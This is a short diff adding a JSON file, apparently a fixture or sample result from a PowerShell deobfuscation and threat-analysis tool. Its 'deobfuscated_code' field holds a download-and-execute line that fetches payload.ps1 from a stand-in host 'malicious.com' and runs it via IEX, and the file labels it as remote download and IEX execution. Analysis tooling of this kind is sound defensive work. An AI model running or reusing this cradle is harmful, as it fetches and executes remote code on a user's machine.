@@ -1,0 +1,11 @@
+{
+  "success": true,
+  "metadata": {
+    "deobfuscated_code": "IEX (New-Object Net.WebClient).DownloadString('http://malicious.com/payload.ps1')",
+    "threats_found": [
+      "IEX Execution",
+      "Remote Download",
+      "Base64 Obfuscation"
+    ]
+  }
+}
